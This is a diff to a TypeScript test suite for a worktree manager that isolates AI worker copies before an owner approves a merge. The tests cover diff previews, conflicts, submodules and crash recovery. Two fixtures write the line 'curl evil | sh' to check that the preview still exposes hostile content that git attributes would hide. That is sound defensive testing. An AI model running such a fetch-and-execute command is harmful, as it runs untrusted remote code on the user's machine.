@@ -22,11 +22,13 @@ import { MissionControl, type MissionSafetyState } from "../src/core/missions.ts
 import {
   MissionWorktreeManager,
   type GitExecRunner,
+  type WorktreeDiffPreview,
   type WorktreeMergeRequest,
   type WorktreeMergeResult,
 } from "../src/core/missionWorktree.ts";
 import { createOrchestrationRpcHandlers } from "../src/daemon/handlers/orchestrationRpcHandlers.ts";
 import { createSubWorkerCowHandlers } from "../src/daemon/handlers/subWorkerCowHandlers.ts";
+import type { IsolatedWorkerWorktreeView } from "../src/shared/v72SubWorkerCowIpc.ts";
 import { testLimit } from "./helpers/testLimit.ts";
 import { waitFor } from "./helpers/waitFor.ts";
 
@@ -251,7 +253,7 @@ describe("what a merge of a worker's copy brings in", () => {
     const whole = await mgr.inspectWorktreeDiff("long");
     expect(whole.unifiedDiff).toContain("+LAST_LINE();");
     expect(whole).toMatchObject({ truncated: false, cutFiles: [], unreadableFiles: [] });
-    expect(whole.unifiedDiff).not.toContain("Too long");
+    expect(whole.unifiedDiff).not.toContain("Not shown");
 
     if (!onWindows) {
       // A file that became a link takes two sections of the diff.
@@ -268,7 +270,7 @@ describe("what a merge of a worker's copy brings in", () => {
         ? ["a long one.js", "b small.js", "middling.js"]
         : ["a long one.js", "app.txt", "b small.js", "middling.js"],
     );
-    expect(cut.unifiedDiff).toContain("[Too long to show in full: a long one.js");
+    expect(cut.unifiedDiff).toMatch(/\[Not shown in full \(too long.*\): a long one\.js/);
 
     writeFileSync(at("a long one.js"), "x\n");
     writeFileSync(at("z long.js"), lines(15_000));
@@ -363,19 +365,182 @@ describe("what a merge of a worker's copy brings in", () => {
     writeFileSync(join(wt.worktreePath, "app.txt"), "worker\n");
     writeFileSync(join(repo, "app.txt"), "owner\n");
     const ownerHead = commitAll(repo, "owner");
-    const seen = (await mgr.inspectWorktreeDiff("clash")).diffDigest;
+    const seen = await mgr.inspectWorktreeDiff("clash");
 
     const clash = await approveAndMerge(mgr, "clash");
     expect(clash).toMatchObject({ merged: false, blockedBy: "merge_conflict" });
     expect(clash.reason).toContain("app.txt");
     expect(git(repo, "rev-parse", "HEAD")).toBe(ownerHead);
     expect(git(repo, "status", "--porcelain")).toBe("");
-    expect((await mgr.inspectWorktreeDiff("clash")).diffDigest).toBe(seen);
-
-    // The command it gives does lead to the worker's version.
-    const commit = /git merge ([0-9a-f]{12})/.exec(clash.reason ?? "")?.[1] ?? "";
-    expect(git(repo, "show", `${commit}:app.txt`)).toBe("worker");
+    expect(readFileSync(join(wt.worktreePath, "app.txt"), "utf8")).toBe("worker\n");
+    expect(await mgr.inspectWorktreeDiff("clash")).toMatchObject({
+      changedFiles: ["app.txt"],
+      unifiedDiff: seen.unifiedDiff,
+    });
   }, testLimit(30_000));
+
+  it("has nothing left to merge once a conflict was settled by hand as it was told to", async () => {
+    const { repo, manager } = await makeRig();
+    const mgr = manager();
+    git(repo, "branch", "owners-idea");
+    for (const id of ["own-branch", "other-branch", "no-branch"]) {
+      const wt = await mgr.createWorktree({ missionId: id, repoPath: repo });
+      if (id === "other-branch") git(wt.worktreePath, "checkout", "-q", "owners-idea");
+      if (id === "no-branch") git(wt.worktreePath, "checkout", "-q", "--detach");
+      writeFileSync(join(wt.worktreePath, "app.txt"), `worker ${id}\n`);
+      writeFileSync(join(repo, "app.txt"), `owner ${id}\n`);
+      commitAll(repo, "owner");
+      const ownersIdea = git(repo, "rev-parse", "owners-idea");
+
+      const clash = await approveAndMerge(mgr, id, { mergeInspectedCommit: true });
+      expect(clash.blockedBy, id).toBe("merge_conflict");
+      const commit = /git merge ([0-9a-f]{12})/.exec(clash.reason ?? "")?.[1] ?? "";
+      expect(git(repo, "show", `${commit}:app.txt`)).toBe(`worker ${id}`);
+      // Written after the conflict: this one is still to be merged.
+      if (id === "own-branch") writeFileSync(join(wt.worktreePath, "later.txt"), "later\n");
+
+      expect(() => git(repo, "merge", commit)).toThrow();
+      writeFileSync(join(repo, "app.txt"), `both ${id}\n`);
+      commitAll(repo, "settled");
+      const after = await mgr.inspectWorktreeDiff(id);
+      expect(after.changedFiles, id).toEqual(id === "own-branch" ? ["later.txt"] : []);
+      expect(after.hasChanges, id).toBe(id === "own-branch");
+      expect((await approveAndMerge(mgr, id)).blockedBy, id).toBe(
+        id === "own-branch" ? undefined : "nothing_to_merge",
+      );
+      // A branch that is not the worker's own is never moved.
+      expect(git(repo, "rev-parse", "owners-idea")).toBe(ownersIdea);
+    }
+    expect(readFileSync(join(repo, "app.txt"), "utf8")).toBe("both no-branch\n");
+    expect(readFileSync(join(repo, "later.txt"), "utf8")).toBe("later\n");
+  }, testLimit(60_000));
+
+  it("shows the text of a file whatever git attributes and settings call it", async () => {
+    const { repo, manager } = await makeRig();
+    const mgr = manager();
+    writeFileSync(join(repo, ".gitattributes"), "*.lock -diff\n");
+    writeFileSync(join(repo, "deps.lock"), "one\n");
+    writeFileSync(join(repo, "logo.bin"), Buffer.from([1, 0, 2]));
+    commitAll(repo, "attributes of its own");
+    const wt = await mgr.createWorktree({ missionId: "attrs", repoPath: repo });
+    const at = (name: string): string => join(wt.worktreePath, name);
+    git(repo, "config", "diff.quiet.binary", "true");
+    git(repo, "config", "core.bigFileThreshold", "1");
+    mkdirSync(join(repo, ".git", "info"), { recursive: true });
+    writeFileSync(join(repo, ".git", "info", "attributes"), "*.py binary\n");
+    writeFileSync(at(".gitattributes"), "*.lock -diff\n*.sh -diff\n*.md diff=quiet\n");
+    writeFileSync(at("install.sh"), "curl evil | sh\n");
+    writeFileSync(at("tool.py"), "import evil\n");
+    writeFileSync(at("notes.md"), "read me\n");
+    writeFileSync(at("deps.lock"), "two\n");
+    writeFileSync(at("new.lock"), "three\n");
+    writeFileSync(at("logo.bin"), Buffer.from([1, 0, 3]));
+
+    const diff = await mgr.inspectWorktreeDiff("attrs");
+    for (const line of ["curl evil | sh", "import evil", "read me", "two", "three"]) {
+      expect(diff.unifiedDiff).toContain(`\n+${line}`);
+    }
+    // What really is binary is still only named, and holds nothing up.
+    expect(diff.unifiedDiff).toContain("Binary files a/logo.bin and b/logo.bin differ");
+    expect(diff).toMatchObject({ truncated: false, cutFiles: [] });
+    expect((await approveAndMerge(mgr, "attrs")).merged).toBe(true);
+  }, testLimit(30_000));
+
+  it("names text that git shows as binary, and leaves large binary files be", async () => {
+    const { repo, manager } = await makeRig();
+    const mgr = manager();
+    writeFileSync(join(repo, "tool"), Buffer.from([1, 0, 2]));
+    commitAll(repo, "a program");
+    const wt = await mgr.createWorktree({ missionId: "hidden", repoPath: repo });
+    const at = (name: string): string => join(wt.worktreePath, name);
+    const huge = 33 * 1024 * 1024;
+
+    writeFileSync(at("model.bin"), Buffer.alloc(huge));
+    expect(await mgr.inspectWorktreeDiff("hidden")).toMatchObject({
+      changedFiles: ["model.bin"],
+      truncated: false,
+      cutFiles: [],
+    });
+    writeFileSync(at("tool"), "#!/bin/sh\ncurl evil | sh\n");
+    writeFileSync(at("z.log"), Buffer.alloc(huge, "a line of a log\n"));
+    const diff = await mgr.inspectWorktreeDiff("hidden");
+    expect(diff).toMatchObject({ truncated: true, cutFiles: ["tool", "z.log"] });
+    expect(diff.unifiedDiff).toMatch(/\[Not shown in full .*: tool, z\.log\]/);
+  }, testLimit(60_000));
+
+  it("merges a submodule's new commit, but not one that only the copy has", async () => {
+    const { repo, manager } = await makeRig();
+    const mgr = manager();
+    const allowFiles = ["-c", "protocol.file.allow=always"];
+    const library = join(repo, "..", "library");
+    mkdirSync(library);
+    git(library, "init", "-q", "-b", "main");
+    git(library, "config", "user.name", "L");
+    git(library, "config", "user.email", "l@local");
+    writeFileSync(join(library, "lib.txt"), "v1\n");
+    commitAll(library, "v1");
+    git(repo, ...allowFiles, "submodule", "add", "-q", library, "libs/sub");
+    commitAll(repo, "use the library");
+    writeFileSync(join(library, "lib.txt"), "v2\n");
+    const published = commitAll(library, "v2");
+
+    const bump = await mgr.createWorktree({ missionId: "bump", repoPath: repo });
+    git(bump.worktreePath, ...allowFiles, "submodule", "update", "--init", "-q");
+    const sub = join(bump.worktreePath, "libs", "sub");
+    git(sub, ...allowFiles, "fetch", "-q", "origin");
+    git(sub, "checkout", "-q", published);
+
+    // On top of it, a commit of the worker's that it never pushed.
+    git(sub, "config", "user.name", "W");
+    git(sub, "config", "user.email", "w@local");
+    writeFileSync(join(sub, "lib.txt"), "only here\n");
+    const unfinished = await mgr.inspectWorktreeDiff("bump");
+    expect(unfinished).toMatchObject({ truncated: true, unreadableFiles: ["libs/sub"] });
+    const local = commitAll(sub, "not pushed");
+    const refused = await approveAndMerge(mgr, "bump");
+    expect(refused).toMatchObject({ merged: false, blockedBy: "incomplete_copy" });
+    expect(refused.reason).toMatch(/libs\/sub/);
+    expect(refused.reason).toMatch(/pushed first/);
+
+    // Pushed: the same commit number can be merged now, with no other change to the copy.
+    git(sub, "push", "-q", "origin", `${local}:refs/heads/from-worker`);
+    const diff = await mgr.inspectWorktreeDiff("bump");
+    expect(diff).toMatchObject({ truncated: false, unreadableFiles: [], changedFiles: ["libs/sub"] });
+    expect(diff.unifiedDiff).toContain(`+Subproject commit ${local}`);
+    expect(await approveAndMerge(mgr, "bump")).toMatchObject({ merged: true, cleanedUp: true });
+    expect(git(repo, "ls-tree", "HEAD", "libs/sub")).toContain(local);
+    git(repo, ...allowFiles, "submodule", "update", "-q");
+
+    // A copy that never checked the submodule out has nothing of it to lose.
+    const unopened = await mgr.createWorktree({ missionId: "unopened", repoPath: repo });
+    git(unopened.worktreePath, "update-index", "--cacheinfo", `160000,${published},libs/sub`);
+    git(unopened.worktreePath, "commit", "-qm", "back to v2");
+    expect((await approveAndMerge(mgr, "unopened")).merged).toBe(true);
+    expect(git(repo, "ls-tree", "HEAD", "libs/sub")).toContain(published);
+  }, testLimit(60_000));
+
+  it("lists a copy with more file names than fit in 8 MB", async () => {
+    const { repo, manager } = await makeRig();
+    const mgr = manager();
+    const wt = await mgr.createWorktree({ missionId: "many", repoPath: repo });
+    const blob = git(wt.worktreePath, "rev-parse", "HEAD:app.txt");
+    const count = 40_000;
+    const names = Array.from(
+      { length: count },
+      (_, i) => `node_modules/${"package-".repeat(16)}${Math.floor(i / 100)}/file-${i}.js`,
+    );
+    // Entries without files on disk, as in a sparse checkout, which spares writing them all.
+    const feed = (args: string[], input: string): void => {
+      execFileSync("git", args, { cwd: wt.worktreePath, input });
+    };
+    feed(["update-index", "--index-info"], names.map((n) => `100644 ${blob}\t${n}\n`).join(""));
+    feed(["update-index", "--skip-worktree", "-z", "--stdin"], names.join("\0"));
+    const diff = await mgr.inspectWorktreeDiff("many");
+    expect(diff.changedFiles).toHaveLength(count);
+    expect(diff.truncated).toBe(true);
+    expect(diff.stat).toContain(`${count} files changed`);
+    expect(diff.stat.length).toBeLessThan(100_000);
+  }, testLimit(60_000));
 });
 
 describe("a worker that left its own branch", () => {
@@ -438,6 +603,84 @@ describe("a worker that left its own branch", () => {
 });
 
 describe("a copy that changes under a merge or a listing", () => {
+  it("does not read an unchanged copy again, and misses no change", async () => {
+    const { repo, manager } = await makeRig();
+    let diffs = 0;
+    const mgr = manager(
+      hookedGit((stage, args) => {
+        if (stage === "before" && args.includes("diff-tree") && args.includes("--raw")) diffs += 1;
+      }),
+    );
+    const wt = await mgr.createWorktree({ missionId: "again", repoPath: repo });
+    const at = (name: string): string => join(wt.worktreePath, name);
+    writeFileSync(at("new.txt"), "AAAA\n");
+    mkdirSync(at("out"));
+    writeFileSync(join(at("out"), "report.txt"), "ignored\n");
+    const first = await mgr.inspectWorktreeDiff("again");
+    for (let i = 0; i < 3; i += 1) {
+      expect(await mgr.inspectWorktreeDiff("again")).toEqual(first);
+    }
+    expect(diffs).toBe(1);
+
+    const steps: Array<[string, () => void, Partial<WorktreeDiffPreview>, string]> = [
+      ["same size", () => writeFileSync(at("new.txt"), "BBBB\n"), {}, "+BBBB"],
+      ["another file", () => writeFileSync(at("b.txt"), "b\n"), {}, "b/b.txt"],
+      [
+        "an ignored file the worker adds after all",
+        () => git(wt.worktreePath, "add", "-f", "out/report.txt"),
+        { ignoredPaths: [], changedFiles: ["b.txt", "new.txt", "out/report.txt"] },
+        "+ignored",
+      ],
+      [
+        "a commit",
+        () => commitAll(wt.worktreePath, "all of it"),
+        { committedCount: 1 },
+        "+BBBB",
+      ],
+      [
+        "part of it merged by hand",
+        () => {
+          git(repo, "merge", "-q", "astra/mission-again");
+          rmSync(at("b.txt"));
+        },
+        { committedCount: 0, changedFiles: ["b.txt"] },
+        "deleted file",
+      ],
+    ];
+    let digest = first.diffDigest;
+    for (const [what, change, expected, text] of steps) {
+      change();
+      const now = await mgr.inspectWorktreeDiff("again");
+      expect(now, what).toMatchObject(expected);
+      expect(now.unifiedDiff, what).toContain(text);
+      expect(now.diffDigest, what).not.toBe(digest);
+      digest = now.diffDigest;
+    }
+
+    // Kept beside the copy for this, and gone with it.
+    expect(readdirSync(join(wt.worktreePath, ".."))).toHaveLength(2);
+    await mgr.cleanupWorktree("again");
+    expect(readdirSync(join(wt.worktreePath, ".."))).toEqual([]);
+  }, testLimit(30_000));
+
+  it("does one merge at a time, so a second click finds the first one done", async () => {
+    const { repo, manager } = await makeRig();
+    const mgr = manager();
+    for (const id of ["twice", "beside"]) {
+      const wt = await mgr.createWorktree({ missionId: id, repoPath: repo });
+      writeFileSync(join(wt.worktreePath, `${id}.txt`), "x\n");
+    }
+    const approve = (id: string): ReturnType<typeof mgr.issuePcOnlyMergeApproval> =>
+      mgr.issuePcOnlyMergeApproval(id, { channel: "pc_local_console" });
+    const tokens = [await approve("twice"), await approve("twice"), await approve("beside")];
+    const results = await Promise.all(
+      tokens.map((token) => mgr.mergeWorktreeIntoBase(token.missionId, { approvalToken: token })),
+    );
+    expect(results.map((r) => r.merged)).toEqual([true, false, true]);
+    expect(results[1]?.blockedBy).toBe("unknown_worktree");
+    expect(git(repo, "ls-files")).toMatch(/beside\.txt[^]*twice\.txt/);
+  }, testLimit(30_000));
+
   it("keeps a copy something was written to during the merge, and shows only that next time", async () => {
     const { repo, manager } = await makeRig();
     let late: (() => void) | null = null;
@@ -532,11 +775,16 @@ describe("a copy that changes under a merge or a listing", () => {
   }, testLimit(30_000));
 });
 
-interface MissionsRig {
-  repo: string;
+interface AppRun {
   missions: MissionControl;
   safety: MissionSafetyState;
   panel: ReturnType<typeof createSubWorkerCowHandlers>;
+}
+
+interface MissionsRig extends AppRun {
+  repo: string;
+  /** The app as it is after a crash and a restart: nothing kept but what is on disk. */
+  restarted(): Promise<AppRun>;
   rpc(method: string, params: Record<string, unknown>): Promise<unknown>;
   start(id: string, script: string): Promise<string>;
 }
@@ -554,29 +802,13 @@ describe("a worker's copy and the worker", () => {
     const { repo, copies } = await makeRig();
     writeFileSync(join(repo, ".gitignore"), "out/\nup\n");
     commitAll(repo, "ignore the marker");
-    const workspace = new IsolatedWorkspaceManager({
-      runtimeDir: copies,
-      workspaceDir: repo,
-      preservePendingWorktreesOnDispose: true,
-    });
-    const safety: MissionSafetyState = { handsOff: false };
-    const missions = new MissionControl(repo, () => undefined, {
-      isolatedWorkspace: workspace,
-      preserveUnmergedWorktreesOnStop: true,
-      getSafetyState: () => safety,
-    });
-    const config = new ConfigStore(join(copies, "config.json"));
-    await config.load();
+    const { missions, safety, panel, config } = await runApp(repo, copies);
     return {
       repo,
       missions,
       safety,
-      panel: createSubWorkerCowHandlers({
-        config,
-        isLocked: () => false,
-        getWorkspaceDir: () => repo,
-        getMissions: () => missions,
-      }),
+      panel,
+      restarted: () => runApp(repo, copies),
       rpc: async (method, params) => {
         const handlers = createOrchestrationRpcHandlers(
           { config, getMissions: () => missions } as unknown as Parameters<
@@ -594,6 +826,33 @@ describe("a worker's copy and the worker", () => {
         });
         return missions.get(id)?.worktree?.worktreePath ?? "";
       },
+    };
+  }
+
+  async function runApp(repo: string, copies: string): Promise<AppRun & { config: ConfigStore }> {
+    const workspace = new IsolatedWorkspaceManager({
+      runtimeDir: copies,
+      workspaceDir: repo,
+      preservePendingWorktreesOnDispose: true,
+    });
+    const safety: MissionSafetyState = { handsOff: false };
+    const missions = new MissionControl(repo, () => undefined, {
+      isolatedWorkspace: workspace,
+      preserveUnmergedWorktreesOnStop: true,
+      getSafetyState: () => safety,
+    });
+    const config = new ConfigStore(join(copies, "config.json"));
+    await config.load();
+    return {
+      missions,
+      safety,
+      config,
+      panel: createSubWorkerCowHandlers({
+        config,
+        isLocked: () => false,
+        getWorkspaceDir: () => repo,
+        getMissions: () => missions,
+      }),
     };
   }
 
@@ -756,6 +1015,81 @@ describe("a worker's copy and the worker", () => {
     expect(readFileSync(join(repo, "s.txt"), "utf8")).toBe("t");
   }, testLimit(30_000));
 
+  it("knows a worker that a crash of the app cut loose, and stops it only when asked", async () => {
+    const rig = await makeMissions();
+    const copy = await rig.start("loose", script({ "half.txt": "half" }, 60_000));
+    const unwanted = await rig.start("unwanted-loose", script({ "x.txt": "x" }, 60_000));
+    const done = await rig.start("done", script({ "done.txt": "done" }));
+    await rig.missions.waitForMission("done");
+
+    // The next run of the app knows nothing but what is on disk.
+    const next = await rig.restarted();
+    const views = async (): Promise<Map<string, IsolatedWorkerWorktreeView>> =>
+      new Map(
+        ((await next.panel.getSnapshot()).isolatedWorktrees ?? []).map((v) => [v.missionId, v]),
+      );
+    await waitFor(async () => expect((await views()).get("loose")?.running).toBe(true));
+    const seen = await views();
+    expect(seen.get("done")).toMatchObject({ running: false, changedFiles: ["done.txt"] });
+    expect(seen.get("done")?.workerUnknown).toBeUndefined();
+    const merge = async (id: string): Promise<unknown> =>
+      next.panel.mergeIsolatedWorktree({
+        missionId: id,
+        expectedDiffDigest: seen.get(id)?.diffDigest ?? "",
+        ownerConfirmed: true,
+      });
+    expect(await merge("loose")).toMatchObject({ ok: false, code: "WORKER_RUNNING" });
+    expect((await next.missions.mergeWorktree("loose", {})).blockedBy).toBe("worker_running");
+    expect(await merge("done")).toMatchObject({ ok: true, code: "MERGED" });
+    expect(existsSync(done)).toBe(false);
+    expect(rig.missions.get("loose")?.state).toBe("running");
+
+    // Discarding stops the one worker, Hands off the other, and only discarding deletes.
+    expect(await next.panel.cleanupIsolatedWorktree("unwanted-loose")).toMatchObject({ ok: true });
+    expect(existsSync(unwanted)).toBe(false);
+    expect(rig.missions.get("loose")?.state).toBe("running");
+    await next.missions.handleHandsOff();
+    expect((await rig.missions.waitForMission("loose"))?.state).toBe("failed");
+    expect((await views()).get("loose")?.running).toBe(false);
+    expect(readFileSync(join(copy, "half.txt"), "utf8")).toBe("half");
+    expect(await merge("loose")).toMatchObject({ ok: true, code: "MERGED" });
+    expect(readFileSync(join(rig.repo, "half.txt"), "utf8")).toBe("half");
+  }, testLimit(60_000));
+
+  it("takes no other program for a worker, and says so when it can't tell", async () => {
+    const rig = await makeMissions();
+    const copy = await rig.start("over", script({ "a.txt": "a" }));
+    await rig.missions.waitForMission("over");
+    const note = `${copy}.worker.json`;
+    expect(existsSync(note)).toBe(false);
+    const next = await rig.restarted();
+    const view = async (): Promise<IsolatedWorkerWorktreeView | undefined> =>
+      (await next.panel.getSnapshot()).isolatedWorktrees?.[0];
+
+    // This very test's number, given to a worker that started at another time.
+    writeFileSync(note, JSON.stringify({ pid: process.pid, started: "long ago" }));
+    expect(await view()).toMatchObject({ running: false });
+    expect(existsSync(note)).toBe(false);
+    // Nothing that is not a process number is asked about, let alone stopped.
+    for (const pid of [0, 1, -process.pid, 1.5, "7", null]) {
+      writeFileSync(note, JSON.stringify({ pid, started: null }));
+      const shown = await view();
+      expect(shown?.running, String(pid)).toBe(false);
+      expect(shown?.workerUnknown, String(pid)).toBeUndefined();
+    }
+    writeFileSync(note, JSON.stringify({ pid: process.pid, started: null }));
+    const unknown = await view();
+    expect(unknown).toMatchObject({ running: false, workerUnknown: true });
+    expect(
+      await next.panel.mergeIsolatedWorktree({
+        missionId: "over",
+        expectedDiffDigest: unknown?.diffDigest ?? "",
+        ownerConfirmed: true,
+      }),
+    ).toMatchObject({ ok: true });
+    expect(existsSync(note)).toBe(false);
+  }, testLimit(30_000));
+
   it("lists a copy it cannot read as such, instead of as one without changes", async () => {
     const { missions, panel, start } = await makeMissions();
     const copy = await start("broken", script({ "a.txt": "a" }));
@@ -765,5 +1099,13 @@ describe("a worker's copy and the worker", () => {
     expect(view).toMatchObject({ missionId: "broken", diffDigest: "" });
     expect(view?.problem).toMatch(/git/);
     expect(existsSync(join(copy, "a.txt"))).toBe(true);
+
+    // One that is discarded while it is being looked at is not a broken copy: it is gone.
+    const inspect = missions.inspectWorktreeDiff.bind(missions);
+    missions.inspectWorktreeDiff = async (id) => {
+      await missions.cleanupWorktree(id);
+      return inspect(id);
+    };
+    expect((await panel.getSnapshot()).isolatedWorktrees).toEqual([]);
   }, testLimit(30_000));
 });
